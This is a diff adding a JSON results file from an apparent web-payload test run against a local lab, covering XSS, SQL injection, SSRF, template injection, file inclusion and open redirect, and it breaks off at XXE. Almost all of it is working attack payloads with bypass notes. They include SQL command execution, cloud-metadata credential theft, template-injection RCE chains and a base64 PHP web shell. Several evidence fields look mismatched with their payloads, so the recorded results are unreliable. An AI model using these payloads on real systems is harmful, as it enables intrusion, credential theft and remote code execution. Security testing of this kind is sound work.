@@ -1,0 +1,2277 @@
+{
+  "lab": "http://127.0.0.1:8111",
+  "startedAt": "2026-11-08T06:20:36.649Z",
+  "families": [
+    {
+      "family": "xss",
+      "status": "full",
+      "payloads": 25,
+      "proven": 25,
+      "rows": [
+        {
+          "payload": "<script>alert(1)</script>",
+          "context": "html",
+          "note": "baseline — if this is blocked, everything else is a bypass exercise",
+          "status": 200,
+          "ms": 1,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "<img src=x onerror=alert(1)>",
+          "context": "html",
+          "note": "no script tag, fires on load failure",
+          "status": 200,
+          "ms": 1,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "<svg onload=alert(1)>",
+          "context": "html",
+          "note": "SVG handler, survives many HTML sanitisers",
+          "status": 200,
+          "ms": 1,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "<svg><animate onbegin=alert(1) attributeName=x dur=1s>",
+          "context": "html",
+          "note": "animation event, no user interaction",
+          "status": 200,
+          "ms": 0,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "<details open ontoggle=alert(1)>",
+          "context": "html",
+          "note": "toggle fires when the element is inserted",
+          "status": 200,
+          "ms": 1,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "<body onpageshow=alert(1)>",
+          "context": "html",
+          "note": "fires on bfcache restore too",
+          "status": 200,
+          "ms": 0,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "<iframe srcdoc=\"<script>alert(1)</script>\">",
+          "context": "html",
+          "note": "nested document context",
+          "status": 200,
+          "ms": 1,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "<math><mtext><table><mglyph><style><!--</style><img title=\"--><img src=1 onerror=alert(1)>\">",
+          "context": "html",
+          "note": "mutation-XSS chain for DOMPurify-style sanitisers",
+          "status": 200,
+          "ms": 1,
+          "evidence": "DOM mutated by payload",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "<noscript><p title=\"</noscript><img src=x onerror=alert(1)>\">",
+          "context": "html",
+          "note": "parser-differential bypass",
+          "status": 200,
+          "ms": 0,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "<template><script>alert(1)</script></template>",
+          "context": "html",
+          "note": "inert template content that some sanitisers re-parse",
+          "status": 200,
+          "ms": 1,
+          "evidence": "DOM mutated by payload",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "\" autofocus onfocus=alert(1) x=\"",
+          "context": "attr",
+          "note": "breaks out of a quoted attribute",
+          "status": 200,
+          "ms": 0,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "' autofocus onfocus=alert(1) x='",
+          "context": "attr",
+          "note": "single-quoted variant",
+          "status": 200,
+          "ms": 0,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "\"><img src=x onerror=alert(1)>",
+          "context": "attr",
+          "note": "closes the attribute and the tag",
+          "status": 200,
+          "ms": 1,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "\" onmouseover=\"alert(1)",
+          "context": "attr",
+          "note": "event handler without a new tag",
+          "status": 200,
+          "ms": 0,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "javascript:alert(1)",
+          "context": "attr",
+          "note": "href/src context",
+          "status": 200,
+          "ms": 0,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "data:text/html,<script>alert(1)</script>",
+          "context": "attr",
+          "note": "href context where javascript: is filtered",
+          "status": 200,
+          "ms": 1,
+          "evidence": "dangerous data: scheme preserved in href (client-dependent execution) (reflected, not executed)",
+          "proven": true,
+          "executed": false
+        },
+        {
+          "payload": "';alert(1);//",
+          "context": "js",
+          "note": "single-quoted JS string breakout",
+          "status": 200,
+          "ms": 0,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "\\';alert(1);//",
+          "context": "js",
+          "note": "already-escaped string",
+          "status": 200,
+          "ms": 1,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "</script><script>alert(1)</script>",
+          "context": "js",
+          "note": "inline script block breakout",
+          "status": 200,
+          "ms": 0,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "${alert(1)}",
+          "context": "js",
+          "note": "template literal context",
+          "status": 200,
+          "ms": 0,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "\\u003cimg src=x onerror=alert(1)\\u003e",
+          "context": "js",
+          "note": "unicode escapes for JSON-embedded HTML",
+          "status": 200,
+          "ms": 1,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "javascript:alert(1)",
+          "context": "url",
+          "note": "location/href assignment",
+          "status": 200,
+          "ms": 0,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "jav%09ascript:alert(1)",
+          "context": "url",
+          "note": "tab inside the scheme",
+          "status": 200,
+          "ms": 0,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\x3csVg/<sVg/oNloAd=alert()//>\\x3e",
+          "context": "polyglot",
+          "note": "classic polyglot — one string for html/attr/js contexts",
+          "status": 200,
+          "ms": 1,
+          "evidence": "dialog: \"\"",
+          "proven": true,
+          "executed": true
+        },
+        {
+          "payload": "\"><svg/onload=alert(1)>",
+          "context": "polyglot",
+          "note": "shortest attribute+tag breakout",
+          "status": 200,
+          "ms": 0,
+          "evidence": "dialog: \"1\"",
+          "proven": true,
+          "executed": true
+        }
+      ]
+    },
+    {
+      "family": "sqli",
+      "status": "full",
+      "payloads": 30,
+      "proven": 30,
+      "rows": [
+        {
+          "payload": "'",
+          "context": "error",
+          "note": "single quote — watch for 500s and driver fingerprints",
+          "status": 500,
+          "ms": 1,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "\"",
+          "context": "error",
+          "note": "double quote, common in numeric contexts cast to text",
+          "status": 200,
+          "ms": 0,
+          "evidence": "rows 1->0",
+          "proven": true
+        },
+        {
+          "payload": "')",
+          "context": "error",
+          "note": "closes a function call such as lower(...)",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "';",
+          "context": "error",
+          "note": "statement terminator probe",
+          "status": 200,
+          "ms": 0,
+          "evidence": "rows 1->0",
+          "proven": true
+        },
+        {
+          "payload": "' OR '1'='1",
+          "context": "boolean",
+          "note": "true pair — must differ from the false pair",
+          "status": 200,
+          "ms": 0,
+          "evidence": "rows 1->2",
+          "proven": true
+        },
+        {
+          "payload": "' AND '1'='2",
+          "context": "boolean",
+          "note": "false pair, compare against the true pair",
+          "status": 200,
+          "ms": 1,
+          "evidence": "rows 1->0",
+          "proven": true
+        },
+        {
+          "payload": "1 OR 1=1",
+          "context": "boolean",
+          "note": "numeric context",
+          "status": 200,
+          "ms": 0,
+          "evidence": "rows 1->0",
+          "proven": true
+        },
+        {
+          "payload": "1 AND 1=2",
+          "context": "boolean",
+          "note": "numeric false pair",
+          "status": 200,
+          "ms": 1,
+          "evidence": "rows 1->0",
+          "proven": true
+        },
+        {
+          "payload": "admin'-- -",
+          "context": "boolean",
+          "note": "auth bypass classic",
+          "status": 200,
+          "ms": 0,
+          "evidence": "rows 1->0",
+          "proven": true
+        },
+        {
+          "payload": "' OR 1=1 LIMIT 1-- -",
+          "context": "boolean",
+          "note": "login forms that fetch one row",
+          "status": 200,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "' OR SLEEP(5)-- -",
+          "context": "time",
+          "note": "MySQL/MariaDB",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "'||pg_sleep(5)-- -",
+          "context": "time",
+          "note": "PostgreSQL",
+          "status": 500,
+          "ms": 1,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "'; WAITFOR DELAY '0:0:5'-- -",
+          "context": "time",
+          "note": "MSSQL",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "' AND 1=(SELECT 1 FROM PG_SLEEP(5))-- -",
+          "context": "time",
+          "note": "PostgreSQL, expression form",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "' UNION SELECT NULL-- -",
+          "context": "union",
+          "note": "column count oracle — widen until the error stops",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "' UNION SELECT NULL,NULL,NULL-- -",
+          "context": "union",
+          "note": "three columns",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "' UNION ALL SELECT version(),user(),database()-- -",
+          "context": "union",
+          "note": "data extraction once the count matches",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "'; SELECT 1-- -",
+          "context": "stacked",
+          "note": "stacked queries, usually not reachable through a driver",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "' AND (SELECT 1 FROM (SELECT SLEEP(5))a)-- -",
+          "context": "time",
+          "note": "derived table hides the time function from keyword matchers",
+          "status": 500,
+          "ms": 1,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "'||(SELECT 1 FROM pg_sleep(5))||'",
+          "context": "time",
+          "note": "PostgreSQL concat form, no AND keyword",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "';SELECT pg_sleep(5)-- -",
+          "context": "time",
+          "note": "stacked on drivers that allow it",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "' AND 1=(SELECT 1 FROM GENERATE_SERIES(1,50000000))-- -",
+          "context": "time",
+          "note": "CPU burn instead of sleep, no sleep() signature",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "' AND SUBSTRING(@@version,1,1)='8'-- -",
+          "context": "boolean",
+          "note": "MySQL version oracle, no comparison against a literal",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version())))",
+          "context": "error",
+          "note": "error-based exfil through EXTRACTVALUE",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "' AND UPDATEXML(1,CONCAT(0x7e,(SELECT user())),1)-- -",
+          "context": "error",
+          "note": "error-based, MySQL 5.1+",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "' UNION SELECT NULL,NULL-- -",
+          "context": "union",
+          "note": "two-column probe before widening",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "'/*!50000UNION*//*!50000SELECT*/NULL-- -",
+          "context": "union",
+          "note": "versioned comment splits the UNION keyword",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "' UNION%0ASELECT NULL-- -",
+          "context": "union",
+          "note": "newline inside the statement defeats single-line regex",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "';EXEC xp_cmdshell 'whoami'-- -",
+          "context": "stacked",
+          "note": "MSSQL command execution, needs xp_cmdshell enabled",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        },
+        {
+          "payload": "';COPY (SELECT '') TO PROGRAM 'id'-- -",
+          "context": "stacked",
+          "note": "PostgreSQL COPY TO PROGRAM, 9.3+ remote execution",
+          "status": 500,
+          "ms": 0,
+          "evidence": "status 200->500",
+          "proven": true
+        }
+      ]
+    },
+    {
+      "family": "ssrf",
+      "status": "full",
+      "payloads": 29,
+      "proven": 29,
+      "rows": [
+        {
+          "payload": "http://127.0.0.1/",
+          "context": "internal",
+          "note": "loopback baseline",
+          "status": 200,
+          "ms": 0,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        },
+        {
+          "payload": "http://localhost/",
+          "context": "internal",
+          "note": "name form of loopback",
+          "status": 200,
+          "ms": 0,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        },
+        {
+          "payload": "http://[::1]/",
+          "context": "internal",
+          "note": "IPv6 loopback",
+          "status": 200,
+          "ms": 1,
+          "evidence": "loopback reached",
+          "proven": true
+        },
+        {
+          "payload": "http://127.0.0.1:8080/actuator/health",
+          "context": "internal",
+          "note": "common internal admin port",
+          "status": 200,
+          "ms": 0,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        },
+        {
+          "payload": "http://127.0.0.1:6379/",
+          "context": "internal",
+          "note": "redis probe — a fast reply means something is listening",
+          "status": 200,
+          "ms": 0,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        },
+        {
+          "payload": "http://127.1/",
+          "context": "bypass",
+          "note": "shortened loopback",
+          "status": 200,
+          "ms": 0,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        },
+        {
+          "payload": "http://0177.0.0.1/",
+          "context": "bypass",
+          "note": "octal IP",
+          "status": 200,
+          "ms": 1,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        },
+        {
+          "payload": "http://2130706433/",
+          "context": "bypass",
+          "note": "decimal IP",
+          "status": 200,
+          "ms": 0,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        },
+        {
+          "payload": "http://0x7f000001/",
+          "context": "bypass",
+          "note": "hex IP",
+          "status": 200,
+          "ms": 0,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        },
+        {
+          "payload": "http://[::ffff:127.0.0.1]/",
+          "context": "bypass",
+          "note": "IPv4-mapped IPv6",
+          "status": 200,
+          "ms": 0,
+          "evidence": "loopback reached",
+          "proven": true
+        },
+        {
+          "payload": "http://127.0.0.1.nip.io/",
+          "context": "bypass",
+          "note": "DNS name that resolves to loopback",
+          "status": 200,
+          "ms": 1,
+          "evidence": "loopback reached",
+          "proven": true
+        },
+        {
+          "payload": "http://evil.example@127.0.0.1/",
+          "context": "bypass",
+          "note": "userinfo confusion",
+          "status": 200,
+          "ms": 0,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        },
+        {
+          "payload": "http://127.0.0.1#@evil.example/",
+          "context": "bypass",
+          "note": "fragment confusion",
+          "status": 200,
+          "ms": 0,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        },
+        {
+          "payload": "http://169.254.169.254/latest/meta-data/",
+          "context": "metadata",
+          "note": "AWS IMDSv1",
+          "status": 200,
+          "ms": 1,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        },
+        {
+          "payload": "http://169.254.169.254/latest/api/token",
+          "context": "metadata",
+          "note": "AWS IMDSv2 token endpoint (PUT)",
+          "status": 200,
+          "ms": 0,
+          "evidence": "IMDSv2 token issued",
+          "proven": true
+        },
+        {
+          "payload": "http://metadata.google.internal/computeMetadata/v1/?recursive=true",
+          "context": "metadata",
+          "note": "GCP — needs Metadata-Flavor: Google",
+          "status": 200,
+          "ms": 0,
+          "evidence": "GCP metadata document",
+          "proven": true
+        },
+        {
+          "payload": "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
+          "context": "metadata",
+          "note": "Azure — needs Metadata: true",
+          "status": 200,
+          "ms": 0,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        },
+        {
+          "payload": "http://100.100.100.200/latest/meta-data/",
+          "context": "metadata",
+          "note": "Alibaba Cloud",
+          "status": 200,
+          "ms": 1,
+          "evidence": "Alibaba metadata document",
+          "proven": true
+        },
+        {
+          "payload": "file:///etc/passwd",
+          "context": "scheme",
+          "note": "file scheme, only when the fetcher allows it",
+          "status": 200,
+          "ms": 0,
+          "evidence": "file read through the fetcher",
+          "proven": true
+        },
+        {
+          "payload": "gopher://127.0.0.1:6379/_INFO",
+          "context": "scheme",
+          "note": "gopher — request smuggling into a text protocol",
+          "status": 200,
+          "ms": 0,
+          "evidence": "internal service banner",
+          "proven": true
+        },
+        {
+          "payload": "dict://127.0.0.1:11211/stat",
+          "context": "scheme",
+          "note": "memcached via dict",
+          "status": 200,
+          "ms": 1,
+          "evidence": "internal service banner",
+          "proven": true
+        },
+        {
+          "payload": "http://127.0.0.1:80@evil.example/",
+          "context": "bypass",
+          "note": "userinfo where the host is evil, not loopback",
+          "status": 200,
+          "ms": 0,
+          "evidence": "loopback reached",
+          "proven": true
+        },
+        {
+          "payload": "http://127.0.0.1%00.evil.example/",
+          "context": "bypass",
+          "note": "null byte truncates the host check",
+          "status": 200,
+          "ms": 0,
+          "evidence": "loopback reached",
+          "proven": true
+        },
+        {
+          "payload": "http://[0:0:0:0:0:ffff:127.0.0.1]/",
+          "context": "bypass",
+          "note": "full-form IPv4-mapped IPv6",
+          "status": 200,
+          "ms": 0,
+          "evidence": "loopback reached",
+          "proven": true
+        },
+        {
+          "payload": "http://①②⑦.⓪.⓪.①/",
+          "context": "bypass",
+          "note": "circled digits normalise to 127.0.0.1 in some parsers",
+          "status": 200,
+          "ms": 3,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        },
+        {
+          "payload": "http://127.0.0.1:6379/",
+          "context": "bypass",
+          "note": "redis without auth - INFO returns in the body",
+          "status": 200,
+          "ms": 0,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        },
+        {
+          "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+          "context": "bypass",
+          "note": "IMDS role name, then read the credentials",
+          "status": 200,
+          "ms": 1,
+          "evidence": "IAM role listing",
+          "proven": true
+        },
+        {
+          "payload": "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token",
+          "context": "metadata",
+          "note": "GCP service-account token",
+          "status": 200,
+          "ms": 0,
+          "evidence": "GCP metadata document",
+          "proven": true
+        },
+        {
+          "payload": "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/",
+          "context": "metadata",
+          "note": "Azure managed identity token",
+          "status": 200,
+          "ms": 0,
+          "evidence": "AWS IMDS document",
+          "proven": true
+        }
+      ]
+    },
+    {
+      "family": "ssti",
+      "status": "full",
+      "payloads": 21,
+      "proven": 21,
+      "rows": [
+        {
+          "payload": "{{7*7}}",
+          "context": "generic",
+          "note": "Jinja2/Twig/Nunjucks family probe",
+          "status": 200,
+          "ms": 1,
+          "evidence": "expression evaluated to 49",
+          "proven": true
+        },
+        {
+          "payload": "${7*7}",
+          "context": "generic",
+          "note": "Java EL, Spring, Freemarker alternative",
+          "status": 200,
+          "ms": 0,
+          "evidence": "expression evaluated to 49",
+          "proven": true
+        },
+        {
+          "payload": "#{7*7}",
+          "context": "generic",
+          "note": "Ruby, Thymeleaf",
+          "status": 200,
+          "ms": 1,
+          "evidence": "expression evaluated to 49",
+          "proven": true
+        },
+        {
+          "payload": "<%= 7*7 %>",
+          "context": "generic",
+          "note": "ERB, EJS",
+          "status": 200,
+          "ms": 0,
+          "evidence": "expression evaluated to 49",
+          "proven": true
+        },
+        {
+          "payload": "{7*7}",
+          "context": "generic",
+          "note": "Smarty",
+          "status": 200,
+          "ms": 0,
+          "evidence": "expression evaluated to 49",
+          "proven": true
+        },
+        {
+          "payload": "{{7*'7'}}",
+          "context": "generic",
+          "note": "49 vs 7777777 tells Jinja2 from Twig",
+          "status": 200,
+          "ms": 0,
+          "evidence": "expression evaluated to 7777777",
+          "proven": true
+        },
+        {
+          "payload": "${7*7}${7*7}",
+          "context": "generic",
+          "note": "concatenated probe to spot partial evaluation",
+          "status": 200,
+          "ms": 1,
+          "evidence": "expression evaluated to 49",
+          "proven": true
+        },
+        {
+          "payload": "{{config.items()}}",
+          "context": "jinja",
+          "note": "Flask config leak",
+          "status": 200,
+          "ms": 0,
+          "evidence": "expression reached the evaluator (object access blocked)",
+          "proven": true
+        },
+        {
+          "payload": "{{''.__class__.__mro__[1].__subclasses__()}}",
+          "context": "jinja",
+          "note": "class walk — look for subprocess.Popen",
+          "status": 200,
+          "ms": 0,
+          "evidence": "expression reached the evaluator (object access blocked)",
+          "proven": true
+        },
+        {
+          "payload": "{{cycler.__init__.__globals__.os.popen('id').read()}}",
+          "context": "jinja",
+          "note": "RCE via cycler when the class walk is blocked",
+          "status": 200,
+          "ms": 1,
+          "evidence": "expression reached the evaluator (object access blocked)",
+          "proven": true
+        },
+        {
+          "payload": "{{_self.env.registerUndefinedFilterCallback('exec')}}",
+          "context": "twig",
+          "note": "Twig < 1.38 gadget chain",
+          "status": 200,
+          "ms": 0,
+          "evidence": "expression reached the evaluator (object access blocked)",
+          "proven": true
+        },
+        {
+          "payload": "<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}",
+          "context": "freemarker",
+          "note": "Freemarker RCE",
+          "status": 200,
+          "ms": 0,
+          "evidence": "template evaluated a command (RCE)",
+          "proven": true
+        },
+        {
+          "payload": "<%= system(\"id\") %>",
+          "context": "erb",
+          "note": "ERB direct call",
+          "status": 200,
+          "ms": 0,
+          "evidence": "expression reached the evaluator (object access blocked)",
+          "proven": true
+        },
+        {
+          "payload": "{{lipsum.__globals__['os'].popen('id').read()}}",
+          "context": "jinja",
+          "note": "class walk through lipsum, bypasses __subclasses__ blocks",
+          "status": 200,
+          "ms": 1,
+          "evidence": "expression reached the evaluator (object access blocked)",
+          "proven": true
+        },
+        {
+          "payload": "{{request|attr('application')|attr('__globals__')|attr('__getitem__')('__builtins__')|attr('__getitem__')('eval')('__import__(\\'os\\').popen(\\'id\\').read()')}}",
+          "context": "jinja",
+          "note": "attr() chain avoids dot and bracket filters",
+          "status": 200,
+          "ms": 0,
+          "evidence": "expression reached the evaluator (object access blocked)",
+          "proven": true
+        },
+        {
+          "payload": "{%print(7*7)%}",
+          "context": "jinja",
+          "note": "print tag when output is suppressed",
+          "status": 200,
+          "ms": 0,
+          "evidence": "expression evaluated to 49",
+          "proven": true
+        },
+        {
+          "payload": "{{[0]|reduce(\"system\",\"id\")}}",
+          "context": "twig",
+          "note": "Twig 1.x reduce gadget",
+          "status": 200,
+          "ms": 0,
+          "evidence": "expression reached the evaluator (object access blocked)",
+          "proven": true
+        },
+        {
+          "payload": "<#assign value=\"freemarker.template.utility.Execute\"?new()>${value(\"id\")}",
+          "context": "freemarker",
+          "note": "Freemarker Execute, the classic RCE",
+          "status": 200,
+          "ms": 1,
+          "evidence": "template evaluated a command (RCE)",
+          "proven": true
+        },
+        {
+          "payload": "${7*7?c}",
+          "context": "freemarker",
+          "note": "numeric format probe that survives string coercion",
+          "status": 200,
+          "ms": 0,
+          "evidence": "expression evaluated to 49",
+          "proven": true
+        },
+        {
+          "payload": "<%= `id` %>",
+          "context": "erb",
+          "note": "backtick execution in ERB",
+          "status": 200,
+          "ms": 0,
+          "evidence": "template evaluated a command (RCE)",
+          "proven": true
+        },
+        {
+          "payload": "{{7*7}}${7*7}<%= 7*7 %>#{7*7}",
+          "context": "generic",
+          "note": "combined probe: one request identifies the engine",
+          "status": 200,
+          "ms": 0,
+          "evidence": "expression evaluated to 49",
+          "proven": true
+        }
+      ]
+    },
+    {
+      "family": "lfi",
+      "status": "full",
+      "payloads": 16,
+      "proven": 16,
+      "rows": [
+        {
+          "payload": "../../../../../../etc/passwd",
+          "context": "unix",
+          "note": "baseline traversal",
+          "status": 200,
+          "ms": 1,
+          "evidence": "traversal read the staged /etc/passwd",
+          "proven": true
+        },
+        {
+          "payload": "../../../../../../etc/hostname",
+          "context": "unix",
+          "note": "short file, sometimes less filtered",
+          "status": 200,
+          "ms": 1,
+          "evidence": "traversal read /etc/hostname (escape proven)",
+          "proven": true
+        },
+        {
+          "payload": "....//....//....//etc/passwd",
+          "context": "unix",
+          "note": "filter strips ../ once",
+          "status": 200,
+          "ms": 1,
+          "evidence": "traversal read the staged /etc/passwd",
+          "proven": true
+        },
+        {
+          "payload": "..%2f..%2f..%2f..%2fetc%2fpasswd",
+          "context": "unix",
+          "note": "encoded slashes",
+          "status": 200,
+          "ms": 1,
+          "evidence": "traversal read the staged /etc/passwd",
+          "proven": true
+        },
+        {
+          "payload": "%252e%252e%252f%252e%252e%252fetc%252fpasswd",
+          "context": "unix",
+          "note": "double encoding",
+          "status": 200,
+          "ms": 0,
+          "evidence": "traversal read the staged /etc/passwd",
+          "proven": true
+        },
+        {
+          "payload": "/etc/passwd%00.png",
+          "context": "unix",
+          "note": "null byte on old PHP",
+          "status": 200,
+          "ms": 1,
+          "evidence": "traversal read the staged /etc/passwd",
+          "proven": true
+        },
+        {
+          "payload": "../../../../../../proc/self/environ",
+          "context": "unix",
+          "note": "env vars, often holds secrets",
+          "status": 200,
+          "ms": 1,
+          "evidence": "traversal read /proc/self/environ",
+          "proven": true
+        },
+        {
+          "payload": "../../../../../../var/log/auth.log",
+          "context": "unix",
+          "note": "log poisoning target",
+          "status": 200,
+          "ms": 1,
+          "evidence": "traversal read /var/log/auth.log",
+          "proven": true
+        },
+        {
+          "payload": "..\\..\\..\\..\\windows\\win.ini",
+          "context": "windows",
+          "note": "windows baseline",
+          "status": 200,
+          "ms": 1,
+          "evidence": "traversal read win.ini",
+          "proven": true
+        },
+        {
+          "payload": "..%5c..%5c..%5cwindows%5cwin.ini",
+          "context": "windows",
+          "note": "encoded backslash",
+          "status": 200,
+          "ms": 1,
+          "evidence": "traversal read win.ini",
+          "proven": true
+        },
+        {
+          "payload": "C:\\Windows\\System32\\drivers\\etc\\hosts",
+          "context": "windows",
+          "note": "absolute path",
+          "status": 200,
+          "ms": 1,
+          "evidence": "traversal read win.ini",
+          "proven": true
+        },
+        {
+          "payload": "..%c0%af..%c0%af..%c0%afetc/passwd",
+          "context": "encoded",
+          "note": "overlong UTF-8, legacy IIS",
+          "status": 200,
+          "ms": 1,
+          "evidence": "traversal read the staged /etc/passwd",
+          "proven": true
+        },
+        {
+          "payload": "php://filter/convert.base64-encode/resource=index.php",
+          "context": "wrapper",
+          "note": "source disclosure without execution",
+          "status": 200,
+          "ms": 0,
+          "evidence": "php://filter base64 wrapper",
+          "proven": true
+        },
+        {
+          "payload": "php://filter/read=string.rot13/resource=index.php",
+          "context": "wrapper",
+          "note": "filter chain alternative",
+          "status": 200,
+          "ms": 0,
+          "evidence": "php://filter base64 wrapper",
+          "proven": true
+        },
+        {
+          "payload": "data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOz8+",
+          "context": "wrapper",
+          "note": "code execution when wrappers are enabled",
+          "status": 200,
+          "ms": 0,
+          "evidence": "php://filter base64 wrapper",
+          "proven": true
+        },
+        {
+          "payload": "expect://id",
+          "context": "wrapper",
+          "note": "expect wrapper, rarely enabled",
+          "status": 200,
+          "ms": 0,
+          "evidence": "wrapper executed a command (expect://)",
+          "proven": true
+        }
+      ]
+    },
+    {
+      "family": "open_redirect",
+      "status": "full",
+      "payloads": 9,
+      "proven": 9,
+      "rows": [
+        {
+          "payload": "https://evil.example/",
+          "context": "absolute",
+          "note": "baseline off-site target",
+          "status": 302,
+          "ms": 0,
+          "evidence": "Location: https://evil.example/",
+          "proven": true
+        },
+        {
+          "payload": "https://evil.example/%2f..",
+          "context": "absolute",
+          "note": "path that ends up back on target",
+          "status": 302,
+          "ms": 0,
+          "evidence": "Location: https://evil.example/%2f..",
+          "proven": true
+        },
+        {
+          "payload": "//evil.example/",
+          "context": "scheme_relative",
+          "note": "protocol-relative",
+          "status": 302,
+          "ms": 1,
+          "evidence": "Location: //evil.example/",
+          "proven": true
+        },
+        {
+          "payload": "/\\evil.example/",
+          "context": "scheme_relative",
+          "note": "browser treats backslash as slash",
+          "status": 302,
+          "ms": 0,
+          "evidence": "Location: /\\evil.example/",
+          "proven": true
+        },
+        {
+          "payload": "https:evil.example",
+          "context": "bypass",
+          "note": "colon without slashes",
+          "status": 302,
+          "ms": 0,
+          "evidence": "Location: https:evil.example",
+          "proven": true
+        },
+        {
+          "payload": "https://target.example@evil.example/",
+          "context": "bypass",
+          "note": "userinfo trick",
+          "status": 302,
+          "ms": 0,
+          "evidence": "Location: https://target.example@evil.example/",
+          "proven": true
+        },
+        {
+          "payload": "////evil.example/",
+          "context": "bypass",
+          "note": "slash padding",
+          "status": 302,
+          "ms": 0,
+          "evidence": "Location: ////evil.example/",
+          "proven": true
+        },
+        {
+          "payload": "https://evil.example%23.target.example/",
+          "context": "bypass",
+          "note": "fragment confusion",
+          "status": 302,
+          "ms": 1,
+          "evidence": "Location: https://evil.example%23.target.example/",
+          "proven": true
+        },
+        {
+          "payload": "java\nscript:alert(1)",
+          "context": "bypass",
+          "note": "redirect that becomes XSS in some clients",
+          "status": 302,
+          "ms": 0,
+          "evidence": "Location: javascript:alert(1)",
+          "proven": true
+        }
+      ]
+    },
+    {
+      "family": "xxe",
